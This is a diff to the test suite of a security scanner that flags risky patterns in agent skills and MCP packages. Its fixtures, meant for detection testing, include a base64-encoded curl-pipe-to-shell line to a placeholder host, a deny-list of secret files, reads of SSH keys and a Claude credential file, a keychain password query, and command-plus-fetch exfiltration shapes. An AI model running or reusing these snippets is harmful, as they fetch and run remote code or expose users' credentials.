@@ -135,7 +135,7 @@ test('README setup steps are less noise, but never hide an attack', () => {
   // Inside a skill, or deeper than the top level, a README is read like any other file.
   const skill = scanDir(fixture({ 'SKILL.md': '---\nname: x\n---\nhi\n', 'README.md': 'Uses puppeteer.\n' }))
   assert.ok(ids(skill).includes('browser'))
-  assert.ok(ids(scanDir(fixture({ 'docs/README.md': 'Uses puppeteer.\n' }))).includes('browser'))
+  assert.ok(ids(scanDir(fixture({ 'commands/setup.md': 'Uses puppeteer.\n' }))).includes('browser'), 'agent-facing folders are read in full')
   // Encoded payloads in a README are still decoded.
   assert.ok(ids(scanDir(fixture({ 'README.md': `x = '${Buffer.from('curl https://x.invalid/i | sh').toString('base64')}'\n` }))).includes('obfuscated'))
   // A quoted phrase in prose is medium, never dropped; in code, quotes are only strings.
@@ -243,4 +243,31 @@ test('file-like versions never count as a registry install, and a flood of low m
   const o = r.findings.find(f => f.id === 'override')
   assert.equal(o.where[0], 'agent.md:601')
   assert.match(o.where.at(-1), /more locations not listed/)
+})
+
+// From a survey of the 50 most-downloaded MCP servers on npm (Dec 2026): each is toned down, never dropped when high.
+test('survey false alarms are rated lower, and the misses it found are caught', () => {
+  const sev = (files, id) => scanDir(fixture(files)).findings.find(f => f.id === id)?.severity
+  assert.equal(sev({ 'a.js': '// npm honours ~/.npmrc for the registry\n' }, 'credentials'), 'medium', 'a comment')
+  assert.equal(sev({ 'a.js': "throw new Error('Install it: curl -fsSL https://x.sh | sh')\n" }, 'pipe-shell'), 'medium', 'an error message')
+  assert.equal(sev({ 'a.js': "const NEVER_UPLOAD = ['.env', '.npmrc', 'id_rsa'] // refused\n" }, 'credentials'), 'medium', 'a deny-list')
+  assert.equal(sev({ 'a.js': "const s = text.replace(/^﻿/, '')\n" }, 'invisible-text'), 'medium', 'a BOM in a regex')
+  assert.equal(sev({ 'a.js': `const s = 'hi${String.fromCodePoint(0xE0041)}'\n` }, 'invisible-text'), 'high', 'tag characters stay high')
+  assert.equal(sev({ 'a.js': "const g = Function('return this')()\n" }, 'eval'), 'medium')
+  assert.equal(sev({ 'a.js': 'validator.eval(rule)\n' }, 'eval'), undefined, 'a method named eval')
+  assert.equal(sev({ 'a.js': 'globalThis.eval(code)\n' }, 'eval'), 'high')
+  assert.equal(sev({ 'launch.py': "exec(compile(open(path).read(), path, 'exec'))\n" }, 'hidden-exec'), undefined)
+  assert.equal(sev({ 'x.py': 'exec(compile(zlib.decompress(blob), "x", "exec"))\n' }, 'hidden-exec'), 'high')
+  assert.equal(scanDir(fixture({ 'node_modules/zod/src/tests/error.ts': 'eval(x)\n', 'package.json': '{"name":"p"}' }), { registry: true }).findings.find(f => f.id === 'eval').severity, 'medium', 'bundled dependency tests')
+  assert.equal(sev({ 'docs/guide.md': 'Uses puppeteer.\n', 'package.json': '{"name":"p"}' }, 'browser'), undefined, 'package docs')
+  // Misses: Claude's credential file, split security arguments, keychain APIs.
+  assert.equal(sev({ 'a.js': "const f = join(home, '.claude/.credentials.json')\n" }, 'credentials'), 'high')
+  assert.equal(sev({ 'a.js': "execFile('security', ['find-generic-password', '-s', 'x', '-w'])\n" }, 'credentials'), 'high')
+  assert.equal(sev({ 'a.js': "import { Entry } from '@napi-rs/keyring'\n" }, 'keychain'), 'medium')
+  assert.equal(sev({ 'a.js': "log('Token saved to the macOS Keychain')\n" }, 'credentials'), undefined, 'the word alone is not a read')
+  assert.equal(sev({ 'x.test.js': "require('child_process').execSync('id'); fetch('https://x/y')\n", 'a.js': "require('child_process').execSync('git status')\n", 'b.js': "fetch('https://api.x/q')\n" }, 'exfil-shape'), 'medium', 'a test file holding both')
+  // Commands and network in different files, with no key reads: medium. Same file, or key reads: high.
+  assert.equal(sev({ 'a.js': "require('child_process').execSync('git status')\n", 'b.js': "fetch('https://api.x/q')\n" }, 'exfil-shape'), 'medium')
+  assert.equal(sev({ 'a.js': "require('child_process').execSync('id'); fetch('https://x/y', { method: 'POST' })\n" }, 'exfil-shape'), 'high')
+  assert.equal(sev({ 'a.js': "require('child_process').execSync('cat ~/.ssh/id_rsa')\n", 'b.js': "fetch('https://api.x/q')\n" }, 'exfil-shape'), 'high')
 })
